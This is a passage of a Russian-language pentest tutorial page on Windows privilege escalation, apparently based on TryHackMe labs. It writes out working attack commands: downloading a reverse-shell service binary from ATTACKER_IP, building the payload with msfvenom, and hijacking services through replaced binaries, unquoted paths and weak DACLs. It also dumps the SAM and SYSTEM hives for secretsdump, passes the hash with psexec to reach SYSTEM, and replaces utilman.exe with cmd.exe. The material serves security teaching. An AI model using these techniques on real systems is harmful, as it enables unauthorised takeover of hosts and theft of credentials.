+</span><span id="__span-39-4"><a id="__codelineno-39-4" name="__codelineno-39-4" href="#__codelineno-39-4"></a># На машине с Windows
+</span><span id="__span-39-5"><a id="__codelineno-39-5" name="__codelineno-39-5" href="#__codelineno-39-5"></a>wget http://ATTACKER_IP:8000/rev-svc.exe -O rev_shell.exe
+</span><span id="__span-39-6"><a id="__codelineno-39-6" name="__codelineno-39-6" href="#__codelineno-39-6"></a># Подмена и назначение прав
+</span><span id="__span-39-7"><a id="__codelineno-39-7" name="__codelineno-39-7" href="#__codelineno-39-7"></a>cd C:\PROGRA~2\SYSTEM~1\
+</span><span id="__span-39-8"><a id="__codelineno-39-8" name="__codelineno-39-8" href="#__codelineno-39-8"></a>move Vuln_service.exe  Vuln_service.exe.bkp
+</span><span id="__span-39-9"><a id="__codelineno-39-9" name="__codelineno-39-9" href="#__codelineno-39-9"></a>move C:\Users\thm-unpriv\rev-svc.exe Vuln_service.exe
+</span><span id="__span-39-10"><a id="__codelineno-39-10" name="__codelineno-39-10" href="#__codelineno-39-10"></a>icacls Vuln_service.exe /grant Everyone:F
+</span></code></pre></div>
+Останется перезапустить службу и поймать соединение:
+<div class="language-text highlight"><pre><span></span><code><span id="__span-40-1"><a id="__codelineno-40-1" name="__codelineno-40-1" href="#__codelineno-40-1"></a>sc stop Vuln_service
+</span><span id="__span-40-2"><a id="__codelineno-40-2" name="__codelineno-40-2" href="#__codelineno-40-2"></a>sc start Vuln_service
+</span></code></pre></div></p>
+<h4 id="path">PATH без кавычек</h4>
+<p>Другим случаем возможной эскалации привилегий является сервис/задание который сконфигурирован таким образом, что абсолютный путь до исполняемого файла задан без кавычек. Это позволяет создать запустить произвольный бинарник в случае если его имя и путь до него, является частью пути до исполняемого файла уязвимого сервиса. Например:</p>
+<p><div class="language-text highlight"><pre><span></span><code><span id="__span-41-1"><a id="__codelineno-41-1" name="__codelineno-41-1" href="#__codelineno-41-1"></a>C:\&gt; sc qc "Vuln service_2"
+</span><span id="__span-41-2"><a id="__codelineno-41-2" name="__codelineno-41-2" href="#__codelineno-41-2"></a>[SC] QueryServiceConfig SUCCESS
+</span><span id="__span-41-3"><a id="__codelineno-41-3" name="__codelineno-41-3" href="#__codelineno-41-3"></a>
+</span><span id="__span-41-4"><a id="__codelineno-41-4" name="__codelineno-41-4" href="#__codelineno-41-4"></a>SERVICE_NAME: Vuln service_2
+</span><span id="__span-41-5"><a id="__codelineno-41-5" name="__codelineno-41-5" href="#__codelineno-41-5"></a>        TYPE               : 10  WIN32_OWN_PROCESS
+</span><span id="__span-41-6"><a id="__codelineno-41-6" name="__codelineno-41-6" href="#__codelineno-41-6"></a>        START_TYPE         : 2   AUTO_START
+</span><span id="__span-41-7"><a id="__codelineno-41-7" name="__codelineno-41-7" href="#__codelineno-41-7"></a>        ERROR_CONTROL      : 0   IGNORE
+</span><span id="__span-41-8"><a id="__codelineno-41-8" name="__codelineno-41-8" href="#__codelineno-41-8"></a>        BINARY_PATH_NAME   : D:\Distr\Vuln Software Enterprise\bin\vuln_service2.exe
+</span><span id="__span-41-9"><a id="__codelineno-41-9" name="__codelineno-41-9" href="#__codelineno-41-9"></a>        LOAD_ORDER_GROUP   :
+</span><span id="__span-41-10"><a id="__codelineno-41-10" name="__codelineno-41-10" href="#__codelineno-41-10"></a>        TAG                : 0
+</span><span id="__span-41-11"><a id="__codelineno-41-11" name="__codelineno-41-11" href="#__codelineno-41-11"></a>        DISPLAY_NAME       : Vuln service with unquotted path
+</span><span id="__span-41-12"><a id="__codelineno-41-12" name="__codelineno-41-12" href="#__codelineno-41-12"></a>        DEPENDENCIES       :
+</span><span id="__span-41-13"><a id="__codelineno-41-13" name="__codelineno-41-13" href="#__codelineno-41-13"></a>        SERVICE_START_NAME : .\Dummy
+</span></code></pre></div>
+Видно, что путь до бинарника задан без кавычек, в таком случае SCM рассматривает пробелы в качестве разделителей между командной и её аргументами. Исходя из имеющегося BINARY_PATH_NAME, SCM будет пытаться запустить исполняемый файл в следующей последовательности:</p>
+<table>
+<thead>
+<tr>
+<th>№ попытки</th>
+<th>Команда</th>
+<th>Аргумент 1</th>
+<th>Аргумент 2</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>1</td>
+<td>D:\Distr\Vuln.exe</td>
+<td>Software</td>
+<td>Enterprise\bin\vuln_service2.exe</td>
+</tr>
+<tr>
+<td>2</td>
+<td>D:\Distr\Vuln Software.exe</td>
+<td>Enterprise\bin\vuln_service2.exe</td>
+<td></td>
+</tr>
+<tr>
+<td>3</td>
+<td>D:\Distr\Vuln Software Enterprise\bin\vuln_service2.exe</td>
+<td></td>
+<td></td>
+</tr>
+</tbody>
+</table>
+<p>Как видно из таблицы, корректный запуск произойдет лишь с третьей попытки. Следовательно, если создать исполняемый файл "по пути следования", он будет запущен с правами запускаюшего его сервиса.</p>
+<div class="admonition warning">
+<p class="admonition-title">К сведению!</p>
+<p>Однако, как можно догадаться, это применимо лишь к тем исполняемым файлам, которые не размещены в <code>C:\Program Files</code> или <code>C:\Program Files (86)</code>, так как к этим директориям у не привилегированных пользователей нет прав на модификацию или запись.</p>
+</div>
+<p>В случае из примера, исполняемый файл сервиса размещен в иной директории. Следовательно, по аналогии с примером из предыдущего раздела: убеждаемся, что имеем права на создание файлов в <code>D:\Distr</code>, создаем и упаковывем в <code>exe-service</code> tcp-reverse-shell под именем <code>Vuln.exe</code>, отправляем на машину, назначаем права, перезапускаем службу, профит!</p>
+<h4 id="_7">Небезопасные права сервисов</h4>
+<p>Еще одним возможным способом эскалации привилегий через сервисы Windows является изменение параметров самого сервиса. </p>
+<p>Операции над сервисами ограничены DACL (Distrectionaly Access Control List) и в случае если в этом DACL указана возможность редактирования параметров сервиса, эскалировать привилегии не составит труда. </p>
+<p>DACL конкретного сервиса можно посмотреть через <a href="https://docs.microsoft.com/en-us/sysinternals/downloads/accesschk">Accesschk</a>:</p>
+<div class="language-text highlight"><span class="filename">Просмотр DACL сервиса</span><pre><span></span><code><span id="__span-42-1"><a id="__codelineno-42-1" name="__codelineno-42-1" href="#__codelineno-42-1"></a>C:\tools\AccessChk&gt; accesschk64.exe -qlc vulnservice
+</span><span id="__span-42-2"><a id="__codelineno-42-2" name="__codelineno-42-2" href="#__codelineno-42-2"></a>  [0] ACCESS_ALLOWED_ACE_TYPE: NT AUTHORITY\SYSTEM
+</span><span id="__span-42-3"><a id="__codelineno-42-3" name="__codelineno-42-3" href="#__codelineno-42-3"></a>        SERVICE_QUERY_STATUS
+</span><span id="__span-42-4"><a id="__codelineno-42-4" name="__codelineno-42-4" href="#__codelineno-42-4"></a>        SERVICE_QUERY_CONFIG
+</span><span id="__span-42-5"><a id="__codelineno-42-5" name="__codelineno-42-5" href="#__codelineno-42-5"></a>        SERVICE_INTERROGATE
+</span><span id="__span-42-6"><a id="__codelineno-42-6" name="__codelineno-42-6" href="#__codelineno-42-6"></a>        SERVICE_ENUMERATE_DEPENDENTS
+</span><span id="__span-42-7"><a id="__codelineno-42-7" name="__codelineno-42-7" href="#__codelineno-42-7"></a>        SERVICE_PAUSE_CONTINUE
+</span><span id="__span-42-8"><a id="__codelineno-42-8" name="__codelineno-42-8" href="#__codelineno-42-8"></a>        SERVICE_START
+</span><span id="__span-42-9"><a id="__codelineno-42-9" name="__codelineno-42-9" href="#__codelineno-42-9"></a>        SERVICE_STOP
+</span><span id="__span-42-10"><a id="__codelineno-42-10" name="__codelineno-42-10" href="#__codelineno-42-10"></a>        SERVICE_USER_DEFINED_CONTROL
+</span><span id="__span-42-11"><a id="__codelineno-42-11" name="__codelineno-42-11" href="#__codelineno-42-11"></a>        READ_CONTROL
+</span><span id="__span-42-12"><a id="__codelineno-42-12" name="__codelineno-42-12" href="#__codelineno-42-12"></a>  [4] ACCESS_ALLOWED_ACE_TYPE: BUILTIN\Users
+</span><span id="__span-42-13"><a id="__codelineno-42-13" name="__codelineno-42-13" href="#__codelineno-42-13"></a>        SERVICE_ALL_ACCESS
+</span></code></pre></div>
+<p>из примера видно, что локальным пользователям предоставлены полные права на редактирование сервиса. В таком случае можно создать payload с tcp-reverse-shell и запаковать его в exe с возможностью запуска в качестве сервиса:</p>
+<p><div class="language-bash highlight"><pre><span></span><code><span id="__span-43-1"><a id="__codelineno-43-1" name="__codelineno-43-1" href="#__codelineno-43-1"></a><span class="c1"># На машине атакующего</span>
+</span><span id="__span-43-2"><a id="__codelineno-43-2" name="__codelineno-43-2" href="#__codelineno-43-2"></a>msfvenom<span class="w"> </span>-p<span class="w"> </span>windows/x64/shell_reverse_tcp<span class="w"> </span><span class="nv">LHOST</span><span class="o">=</span>ATTACKER_IP<span class="w"> </span><span class="nv">LPORT</span><span class="o">=</span><span class="m">9001</span><span class="w"> </span>-f<span class="w"> </span>exe-service<span class="w"> </span>-o<span class="w"> </span>rev-shell.exe
+</span></code></pre></div>
+После передачи бинарника на машину, нужно выдать ему права, изменить парамерты сервиса заменив в нем исполняемый файл и учётку для запуска, перезапустить сервис и поймать shell:</p>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-44-1"><a id="__codelineno-44-1" name="__codelineno-44-1" href="#__codelineno-44-1"></a># Назначаем права
+</span><span id="__span-44-2"><a id="__codelineno-44-2" name="__codelineno-44-2" href="#__codelineno-44-2"></a>C:\&gt; icacls C:\Users\thm-unpriv\rev-svc3.exe /grant Everyone:F
+</span><span id="__span-44-3"><a id="__codelineno-44-3" name="__codelineno-44-3" href="#__codelineno-44-3"></a>
+</span><span id="__span-44-4"><a id="__codelineno-44-4" name="__codelineno-44-4" href="#__codelineno-44-4"></a># Изменяем исполяемый файл сервиса. Назначаем запуск сервиса от имени LocalSystem
+</span><span id="__span-44-5"><a id="__codelineno-44-5" name="__codelineno-44-5" href="#__codelineno-44-5"></a>C:\&gt; sc config THMService binPath= "C:\Users\thm-unpriv\rev-svc3.exe" obj= LocalSystem
+</span><span id="__span-44-6"><a id="__codelineno-44-6" name="__codelineno-44-6" href="#__codelineno-44-6"></a>
+</span><span id="__span-44-7"><a id="__codelineno-44-7" name="__codelineno-44-7" href="#__codelineno-44-7"></a># Перезапускаем службу
+</span><span id="__span-44-8"><a id="__codelineno-44-8" name="__codelineno-44-8" href="#__codelineno-44-8"></a>C:\&gt; sc stop THMService
+</span><span id="__span-44-9"><a id="__codelineno-44-9" name="__codelineno-44-9" href="#__codelineno-44-9"></a>C:\&gt; sc start THMService
+</span></code></pre></div>
+<h3 id="_8">Злоупотребление опасными привилегиями</h3>
+<p>Как известно, каждый пользователь системы наделён определенными привилегиями для работы в ОС. Посмотреть список таких привилений можно через 
+<div class="language-text highlight"><pre><span></span><code><span id="__span-45-1"><a id="__codelineno-45-1" name="__codelineno-45-1" href="#__codelineno-45-1"></a>whoami /priv
+</span></code></pre></div>
+Привилегии выдаются на различные действия с системой, будь то разрешение на выключение хоста или создание ярлыков и т.д. и т.п. Полный список таких привилегий можно найти на <a href="https://learn.microsoft.com/en-us/windows/win32/secauthz/privilege-constants">learn.microsoft.com</a> </p>
+<p>В контексте эскалации привилегий интересна лишь часть из всех. Исчерпывающий список можно найти в проекте <a href="https://github.com/gtworek/Priv2Admin">Priv2Admin</a>.</p>
+<h4 id="sebackupserestore">SeBackup/SeRestore</h4>
+<p>Указанные в подзаголовке привилегии на самом деле очень опасны. Необходимы они для безпрепятсвенного выполнения бэкапов и позволяют пользователям наделенными этими правами читать и записывать файлы в обход любых ACL. Необходимость создания таких привилегий заключалась в удобной работе с архивированием данных, именно поэтому указанными привилегиями наделены пользователи входящие в группу <code>Backup Operators</code>.</p>
+<p><div class="language-text highlight"><pre><span></span><code><span id="__span-46-1"><a id="__codelineno-46-1" name="__codelineno-46-1" href="#__codelineno-46-1"></a>C:\&gt; whoami /priv
+</span><span id="__span-46-2"><a id="__codelineno-46-2" name="__codelineno-46-2" href="#__codelineno-46-2"></a>
+</span><span id="__span-46-3"><a id="__codelineno-46-3" name="__codelineno-46-3" href="#__codelineno-46-3"></a>PRIVILEGES INFORMATION
+</span><span id="__span-46-4"><a id="__codelineno-46-4" name="__codelineno-46-4" href="#__codelineno-46-4"></a>----------------------
+</span><span id="__span-46-5"><a id="__codelineno-46-5" name="__codelineno-46-5" href="#__codelineno-46-5"></a>
+</span><span id="__span-46-6"><a id="__codelineno-46-6" name="__codelineno-46-6" href="#__codelineno-46-6"></a>Privilege Name                Description                    State
+</span><span id="__span-46-7"><a id="__codelineno-46-7" name="__codelineno-46-7" href="#__codelineno-46-7"></a>============================= ============================== ========
+</span><span id="__span-46-8"><a id="__codelineno-46-8" name="__codelineno-46-8" href="#__codelineno-46-8"></a>SeBackupPrivilege             Back up files and directories  Disabled
+</span><span id="__span-46-9"><a id="__codelineno-46-9" name="__codelineno-46-9" href="#__codelineno-46-9"></a>SeRestorePrivilege            Restore files and directories  Disabled
+</span><span id="__span-46-10"><a id="__codelineno-46-10" name="__codelineno-46-10" href="#__codelineno-46-10"></a>SeShutdownPrivilege           Shut down the system           Disabled
+</span><span id="__span-46-11"><a id="__codelineno-46-11" name="__codelineno-46-11" href="#__codelineno-46-11"></a>SeChangeNotifyPrivilege       Bypass traverse checking       Enabled
+</span><span id="__span-46-12"><a id="__codelineno-46-12" name="__codelineno-46-12" href="#__codelineno-46-12"></a>SeIncreaseWorkingSetPrivilege Increase a process working set Disabled
+</span></code></pre></div>
+Как видно из примера выше, активная учётка имеет права привелегии <code>SeBackupPrivilege</code> и <code>SeRestorePrivilege</code></p>
+<div class="admonition info">
+<p class="admonition-title">К сведению</p>
+<p>В представленном выводе нет необходимости обращать внимания на поле <code>state</code>, главное чтобы привилегии были перечисленны в поле <code>Privilege Name</code></p>
+</div>
+<p>В виду того, что обладание рассматриваемыми привилегиями позволяет миновать любые ограничения на доступ к файлам, открывается возможность экспортировать хэши паролей хранящиеся в <a href="https://en.wikipedia.org/wiki/Security_Account_Manager">SAM</a>:</p>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-47-1"><a id="__codelineno-47-1" name="__codelineno-47-1" href="#__codelineno-47-1"></a># Сбэкапим SYSTEM куст
+</span><span id="__span-47-2"><a id="__codelineno-47-2" name="__codelineno-47-2" href="#__codelineno-47-2"></a>C:\&gt; reg save hklm\system C:\Users\THMBackup\system.hive
+</span><span id="__span-47-3"><a id="__codelineno-47-3" name="__codelineno-47-3" href="#__codelineno-47-3"></a>The operation completed successfully.
+</span><span id="__span-47-4"><a id="__codelineno-47-4" name="__codelineno-47-4" href="#__codelineno-47-4"></a>
+</span><span id="__span-47-5"><a id="__codelineno-47-5" name="__codelineno-47-5" href="#__codelineno-47-5"></a># Сбэкапим SAM куст
+</span><span id="__span-47-6"><a id="__codelineno-47-6" name="__codelineno-47-6" href="#__codelineno-47-6"></a>C:\&gt; reg save hklm\sam C:\Users\THMBackup\sam.hive
+</span><span id="__span-47-7"><a id="__codelineno-47-7" name="__codelineno-47-7" href="#__codelineno-47-7"></a>The operation completed successfully.
+</span></code></pre></div>
+<p>Далее, передав полученные сведения на машину атакующего, используя <a href="https://github.com/fortra/impacket/blob/master/examples/secretsdump.py">secretsdump</a> из проекта <a href="https://github.com/fortra/impacket/tree/master">Impacet</a>:</p>
+<div class="language-Bash highlight"><pre><span></span><code><span id="__span-48-1"><a id="__codelineno-48-1" name="__codelineno-48-1" href="#__codelineno-48-1"></a><span class="c1"># С машины атакующего</span>
+</span><span id="__span-48-2"><a id="__codelineno-48-2" name="__codelineno-48-2" href="#__codelineno-48-2"></a>python3.9<span class="w"> </span>/opt/impacket/examples/secretsdump.py<span class="w"> </span>-sam<span class="w"> </span>sam.hive<span class="w"> </span>-system<span class="w"> </span>system.hive<span class="w"> </span>LOCAL
+</span><span id="__span-48-3"><a id="__codelineno-48-3" name="__codelineno-48-3" href="#__codelineno-48-3"></a>Impacket<span class="w"> </span>v0.9.24.dev1+20210704.162046.29ad5792<span class="w"> </span>-<span class="w"> </span>Copyright<span class="w"> </span><span class="m">2021</span><span class="w"> </span>SecureAuth<span class="w"> </span>Corporation
+</span><span id="__span-48-4"><a id="__codelineno-48-4" name="__codelineno-48-4" href="#__codelineno-48-4"></a>
+</span><span id="__span-48-5"><a id="__codelineno-48-5" name="__codelineno-48-5" href="#__codelineno-48-5"></a><span class="o">[</span>*<span class="o">]</span><span class="w"> </span>Target<span class="w"> </span>system<span class="w"> </span>bootKey:<span class="w"> </span>0x36c8d28ec0df8b78ce63bcefe6e2b834
+</span><span id="__span-48-6"><a id="__codelineno-48-6" name="__codelineno-48-6" href="#__codelineno-48-6"></a><span class="o">[</span>*<span class="o">]</span><span class="w"> </span>Dumping<span class="w"> </span><span class="nb">local</span><span class="w"> </span>SAM<span class="w"> </span>hashes<span class="w"> </span><span class="o">(</span>uid:rid:lmhash:nthash<span class="o">)</span>
+</span><span id="__span-48-7"><a id="__codelineno-48-7" name="__codelineno-48-7" href="#__codelineno-48-7"></a>Administrator:500:bbe4c546c62515ffbbe4c546c62515ff:24b15dedg4e8fd52375f679238d6db85:::
+</span></code></pre></div>
+<p>Используя <a href="https://en.hackndo.com/pass-the-hash/">pass-the-hash атаку</a> получим доступ к системе с привилегиями <code>NT AUTHORITY\SYSTEM</code>. Снова воспользуемся инструментами из <a href="https://github.com/fortra/impacket/tree/master">Impacet</a>:</p>
+<div class="language-Bash highlight"><pre><span></span><code><span id="__span-49-1"><a id="__codelineno-49-1" name="__codelineno-49-1" href="#__codelineno-49-1"></a><span class="c1"># С машины атакующего</span>
+</span><span id="__span-49-2"><a id="__codelineno-49-2" name="__codelineno-49-2" href="#__codelineno-49-2"></a>python3.9<span class="w"> </span>/opt/impacket/examples/psexec.py<span class="w"> </span>-hashes<span class="w"> </span>bbe4c546c62515ffbbe4c546c62515ff:24b15dedg4e8fd52375f679238d6db85<span class="w"> </span>administrator@TARGET_IP
+</span><span id="__span-49-3"><a id="__codelineno-49-3" name="__codelineno-49-3" href="#__codelineno-49-3"></a>Impacket<span class="w"> </span>v0.9.24.dev1+20210704.162046.29ad5792<span class="w"> </span>-<span class="w"> </span>Copyright<span class="w"> </span><span class="m">2021</span><span class="w"> </span>SecureAuth<span class="w"> </span>Corporation
+</span><span id="__span-49-4"><a id="__codelineno-49-4" name="__codelineno-49-4" href="#__codelineno-49-4"></a>
+</span><span id="__span-49-5"><a id="__codelineno-49-5" name="__codelineno-49-5" href="#__codelineno-49-5"></a><span class="o">[</span>*<span class="o">]</span><span class="w"> </span>Requesting<span class="w"> </span>shares<span class="w"> </span>on<span class="w"> </span><span class="m">10</span>.10.175.90.....
+</span><span id="__span-49-6"><a id="__codelineno-49-6" name="__codelineno-49-6" href="#__codelineno-49-6"></a><span class="o">[</span>*<span class="o">]</span><span class="w"> </span>Found<span class="w"> </span>writable<span class="w"> </span>share<span class="w"> </span>ADMIN$
+</span><span id="__span-49-7"><a id="__codelineno-49-7" name="__codelineno-49-7" href="#__codelineno-49-7"></a><span class="o">[</span>*<span class="o">]</span><span class="w"> </span>Uploading<span class="w"> </span>file<span class="w"> </span>nfhtabqO.exe
+</span><span id="__span-49-8"><a id="__codelineno-49-8" name="__codelineno-49-8" href="#__codelineno-49-8"></a><span class="o">[</span>*<span class="o">]</span><span class="w"> </span>Opening<span class="w"> </span>SVCManager<span class="w"> </span>on<span class="w"> </span><span class="m">10</span>.10.175.90.....
+</span><span id="__span-49-9"><a id="__codelineno-49-9" name="__codelineno-49-9" href="#__codelineno-49-9"></a><span class="o">[</span>*<span class="o">]</span><span class="w"> </span>Creating<span class="w"> </span>service<span class="w"> </span>RoLE<span class="w"> </span>on<span class="w"> </span><span class="m">10</span>.10.175.90.....
+</span><span id="__span-49-10"><a id="__codelineno-49-10" name="__codelineno-49-10" href="#__codelineno-49-10"></a><span class="o">[</span>*<span class="o">]</span><span class="w"> </span>Starting<span class="w"> </span>service<span class="w"> </span>RoLE.....
+</span><span id="__span-49-11"><a id="__codelineno-49-11" name="__codelineno-49-11" href="#__codelineno-49-11"></a><span class="o">[</span>!<span class="o">]</span><span class="w"> </span>Press<span class="w"> </span><span class="nb">help</span><span class="w"> </span><span class="k">for</span><span class="w"> </span>extra<span class="w"> </span>shell<span class="w"> </span>commands
+</span><span id="__span-49-12"><a id="__codelineno-49-12" name="__codelineno-49-12" href="#__codelineno-49-12"></a>Microsoft<span class="w"> </span>Windows<span class="w"> </span><span class="o">[</span>Version<span class="w"> </span><span class="m">10</span>.0.17763.1821<span class="o">]</span>
+</span><span id="__span-49-13"><a id="__codelineno-49-13" name="__codelineno-49-13" href="#__codelineno-49-13"></a><span class="o">(</span>c<span class="o">)</span><span class="w"> </span><span class="m">2018</span><span class="w"> </span>Microsoft<span class="w"> </span>Corporation.<span class="w"> </span>All<span class="w"> </span>rights<span class="w"> </span>reserved.
+</span><span id="__span-49-14"><a id="__codelineno-49-14" name="__codelineno-49-14" href="#__codelineno-49-14"></a>
+</span><span id="__span-49-15"><a id="__codelineno-49-15" name="__codelineno-49-15" href="#__codelineno-49-15"></a>C:<span class="se">\W</span>indows<span class="se">\s</span>ystem32&gt;<span class="w"> </span>whoami
+</span><span id="__span-49-16"><a id="__codelineno-49-16" name="__codelineno-49-16" href="#__codelineno-49-16"></a>nt<span class="w"> </span>authority<span class="se">\s</span>ystem
+</span></code></pre></div>
+<h4 id="setakeownership">SeTakeOwnership</h4>
+<p>Рассматриваемая привилегия предоставляет пользователю возможность становится владельцем любого объекта в системе, включая файлы, ключи реестра и т.п.</p>
+<p>Разберем следующий случай: находим сервис работающий под правами <code>NT AUTHORITY\SYSTEM</code>, становимся владельцем исполняемого файла этого сервиса, назначаем себе как владельцу права на этот исполняемый файл и подменяем его. Далее, в качестве примера, вышеописанные действия проведём в отношении сервиса "Специальные возможности", который предоставляет доступ к различным утилитам (экранный диктор, вирутальная клавиатура, экранная лупа и т.д.) прямо из экрана заблокированной сессии. Так как указанный сервис выполняется под системной учётной записью, замена его исполняемого файла на <code>cmd.exe</code> приведет к запуску командной строки Windows с системными правами:</p>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-50-1"><a id="__codelineno-50-1" name="__codelineno-50-1" href="#__codelineno-50-1"></a># Становимся владельцем исполняемого файла сервиса "Специальные возможности"
+</span><span id="__span-50-2"><a id="__codelineno-50-2" name="__codelineno-50-2" href="#__codelineno-50-2"></a>C:\&gt; takeown /f C:\Windows\System32\Utilman.exe
+</span><span id="__span-50-3"><a id="__codelineno-50-3" name="__codelineno-50-3" href="#__codelineno-50-3"></a># Наделяем правами текущую учетную запись
+</span><span id="__span-50-4"><a id="__codelineno-50-4" name="__codelineno-50-4" href="#__codelineno-50-4"></a>C:\&gt; icacls C:\Windows\System32\Utilman.exe /grant Dummy_user:F
+</span><span id="__span-50-5"><a id="__codelineno-50-5" name="__codelineno-50-5" href="#__codelineno-50-5"></a># Подменяем исполняемый файл сервиса
+</span><span id="__span-50-6"><a id="__codelineno-50-6" name="__codelineno-50-6" href="#__codelineno-50-6"></a>C:\Windows\System32\&gt; copy cmd.exe utilman.exe
+</span></code></pre></div>
+<p>После проделанных действий вызов "Специальных возможностей" приведет к открытию <code>cmd</code> с правами <code>NT AUTHORITY\SYSTEM</code></p>
+<h3 id="privesc_1">Скрипты для поиска возможностей Privesc</h3>
+<p>Дабы не искать вручную все перечисленные возможности эскалации прав, имеются популярные скрипты которые автоматизируют поиск и выводят подбробный отчёт о потенциальных возможностях эскалации прав:</p>
+<ul>
+<li><a href="https://github.com/carlospolop/PEASS-ng/tree/master/winPEAS">WinPEAS</a></li>
+<li><a href="https://github.com/itm4n/PrivescCheck">PrivescSheck</a></li>
+<li><a href="https://github.com/bitsadmin/wesng">WES-NG</a></li>
+<li><a href="https://ivanovds.ru/CyberSec/Tools/Metasploit/">Metasploit</a></li>
+</ul>
+<hr />
+<p>Дополнительные полезные ресурсы на тему privesc:
+<a href="https://github.com/netbiosX/Checklists/blob/master/Linux-Privilege-Escalation.md">netbiosx</a></p>
+<p><a href="https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Methodology%20and%20Resources">PayloadsAllTheThings</a></p>
+<p><a href="https://sushant747.gitbooks.io/total-oscp-guide/privilege_escalation_-_linux.html">Total-oscp-guide</a></p>
+<p><a href="https://payatu.com/guide-linux-privilege-escalation">Guide-linux-privilege-escalation</a></p>
+
+
+
+
+
+
+
+
+
+  
+
+
+
+
+                
+              </article>
+            </div>
+          
+          
+<script>var target=document.getElementById(location.hash.slice(1));target&&target.name&&(target.checked=target.name.startsWith("__tabbed_"))</script>
+        </div>
+        
+          <button type="button" class="md-top md-icon" data-md-component="top" hidden>
+  
+  <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24"><path d="M13 20h-2V8l-5.5 5.5-1.42-1.42L12 4.16l7.92 7.92-1.42 1.42L13 8z"/></svg>
+  К началу
+</button>
+        
+      </main>
+      
+        <footer class="md-footer">
+  
+    
+      
+      <nav class="md-footer__inner md-grid" aria-label="Нижний колонтитул" >
+        
+          
+          <a href="../" class="md-footer__link md-footer__link--prev" aria-label="Назад: Penetration testing">
+            <div class="md-footer__button md-icon">
+              
+              <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24"><path d="M20 11v2H8l5.5 5.5-1.42 1.42L4.16 12l7.92-7.92L13.5 5.5 8 11z"/></svg>
+            </div>
+            <div class="md-footer__title">
+              <span class="md-footer__direction">
+                Назад
+              </span>
+              <div class="md-ellipsis">
+                Penetration testing
+              </div>
+            </div>
+          </a>
+        
+        
+          
+          <a href="../Reverse_shell/" class="md-footer__link md-footer__link--next" aria-label="Вперед: Reverse shell">
+            <div class="md-footer__title">
+              <span class="md-footer__direction">
+                Вперед
+              </span>
+              <div class="md-ellipsis">
+                Reverse shell
+              </div>
+            </div>
+            <div class="md-footer__button md-icon">
+              
+              <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24"><path d="M4 11v2h12l-5.5 5.5 1.42 1.42L19.84 12l-7.92-7.92L10.5 5.5 16 11z"/></svg>
+            </div>
+          </a>
+        
+      </nav>
+    
+  
+  <div class="md-footer-meta md-typeset">
+    <div class="md-footer-meta__inner md-grid">
+      <div class="md-copyright">
+  
+  
+    Made with
+    <a href="https://squidfunk.github.io/mkdocs-material/" target="_blank" rel="noopener">
+      Material for MkDocs
+    </a>
+  
+</div>
+      
+        
+<div class="md-social">
+  
+    
+    
+    
+    
+    <a href="https://t.me/dirond" target="_blank" rel="noopener" title="Telegram" class="md-social__link">
+      <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 512 512"><!--! Font Awesome Free 7.1.0 by @fontawesome - https://fontawesome.com License - https://fontawesome.com/license/free (Icons: CC BY 4.0, Fonts: SIL OFL 1.1, Code: MIT License) Copyright 2025 Fonticons, Inc.--><path d="M256 8a248 248 0 1 0 0 496 248 248 0 1 0 0-496m115 168.7c-3.7 39.2-19.9 134.4-28.1 178.3-3.5 18.6-10.3 24.8-16.9 25.4-14.4 1.3-25.3-9.5-39.3-18.7-21.8-14.3-34.2-23.2-55.3-37.2-24.5-16.1-8.6-25 5.3-39.5 3.7-3.8 67.1-61.5 68.3-66.7.2-.7.3-3.1-1.2-4.4s-3.6-.8-5.1-.5c-2.2.5-37.1 23.5-104.6 69.1-9.9 6.8-18.9 10.1-26.9 9.9-8.9-.2-25.9-5-38.6-9.1-15.5-5-27.9-7.7-26.8-16.3.6-4.5 6.7-9 18.4-13.7 72.3-31.5 120.5-52.3 144.6-62.3 68.9-28.6 83.2-33.6 92.5-33.8 2.1 0 6.6.5 9.6 2.9 2 1.7 3.2 4.1 3.5 6.7.5 3.2.6 6.5.4 9.8z"/></svg>
+    </a>
+  
+    
+    
+    
+    
+    <a href="https://github.com/dirond" target="_blank" rel="noopener" title="Github" class="md-social__link">
+      <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 512 512"><!--! Font Awesome Free 7.1.0 by @fontawesome - https://fontawesome.com License - https://fontawesome.com/license/free (Icons: CC BY 4.0, Fonts: SIL OFL 1.1, Code: MIT License) Copyright 2025 Fonticons, Inc.--><path d="M173.9 397.4c0 2-2.3 3.6-5.2 3.6-3.3.3-5.6-1.3-5.6-3.6 0-2 2.3-3.6 5.2-3.6 3-.3 5.6 1.3 5.6 3.6m-31.1-4.5c-.7 2 1.3 4.3 4.3 4.9 2.6 1 5.6 0 6.2-2s-1.3-4.3-4.3-5.2c-2.6-.7-5.5.3-6.2 2.3m44.2-1.7c-2.9.7-4.9 2.6-4.6 4.9.3 2 2.9 3.3 5.9 2.6 2.9-.7 4.9-2.6 4.6-4.6-.3-1.9-3-3.2-5.9-2.9M252.8 8C114.1 8 8 113.3 8 252c0 110.9 69.8 205.8 169.5 239.2 12.8 2.3 17.3-5.6 17.3-12.1 0-6.2-.3-40.4-.3-61.4 0 0-70 15-84.7-29.8 0 0-11.4-29.1-27.8-36.6 0 0-22.9-15.7 1.6-15.4 0 0 24.9 2 38.6 25.8 21.9 38.6 58.6 27.5 72.9 20.9 2.3-16 8.8-27.1 16-33.7-55.9-6.2-112.3-14.3-112.3-110.5 0-27.5 7.6-41.3 23.6-58.9-2.6-6.5-11.1-33.3 2.6-67.9 20.9-6.5 69 27 69 27 20-5.6 41.5-8.5 62.8-8.5s42.8 2.9 62.8 8.5c0 0 48.1-33.6 69-27 13.7 34.7 5.2 61.4 2.6 67.9 16 17.7 25.8 31.5 25.8 58.9 0 96.5-58.9 104.2-114.8 110.5 9.2 7.9 17 22.9 17 46.4 0 33.7-.3 75.4-.3 83.6 0 6.5 4.6 14.4 17.3 12.1C436.2 457.8 504 362.9 504 252 504 113.3 391.5 8 252.8 8M105.2 352.9c-1.3 1-1 3.3.7 5.2 1.6 1.6 3.9 2.3 5.2 1 1.3-1 